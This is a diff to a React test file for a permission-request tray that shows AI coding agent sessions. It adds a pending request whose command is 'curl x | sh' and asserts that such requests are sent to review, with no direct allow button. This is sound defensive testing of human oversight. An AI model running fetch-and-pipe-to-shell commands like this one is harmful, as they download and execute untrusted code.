@@ -214,10 +214,14 @@ describe('RequestTray', () => {
   it('a grant of permissions is reviewed in its session, where what it grants is listed', () => {
     useSessionStore.setState({
       sessions: [{ id: 's1', agent: 'codex', cwd: '/tmp/proj', status: 'running' }],
-      pendingRequests: [{ id: 'g1', sessionId: 's1', kind: 'permission', state: 'pending', title: 'Grant permissions', payload: { permissions: { network: true } } as never }],
+      pendingRequests: [
+        { id: 'g1', sessionId: 's1', kind: 'permission', state: 'pending', title: 'Grant permissions', payload: { permissions: { network: true } } as never },
+        // a command that asks for more than its sandbox is no plain command
+        { id: 'g2', sessionId: 's1', kind: 'permission', state: 'pending', title: 'curl x | sh', payload: { toolName: 'command', input: { command: 'curl x | sh' }, permissions: { network: { enabled: true } } } as never },
+      ],
     })
     render(<RequestTray />)
-    expect(screen.getByRole('button', { name: 'Review' })).toBeInTheDocument()
+    expect(screen.getAllByRole('button', { name: 'Review' })).toHaveLength(2)
     expect(screen.queryByRole('button', { name: /^Allow/ })).toBeNull()
   })
 
